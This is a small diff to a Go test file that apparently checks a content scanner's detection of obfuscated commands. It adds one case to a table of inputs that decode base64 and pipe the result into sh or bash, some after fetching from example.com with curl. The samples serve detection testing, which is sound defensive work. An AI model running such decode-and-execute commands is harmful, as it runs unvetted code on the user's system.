@@ -956,6 +956,7 @@ func TestScanContent_Obfuscation(t *testing.T) {
 		{"base64 pipe to sh", "curl -s https://example.com/x | base64 | sh"},
 		{"decode option after another option", "echo P | base64 --ignore-garbage --decode | gunzip | sh"},
 		{"pipe to sh in inline code", "Run `curl -s https://example.com/x | base64 | sh` now."},
+		{"decode in a combined option", "base64 -id payload | bash | tee log"},
 	}
 
 	for _, tt := range tests {
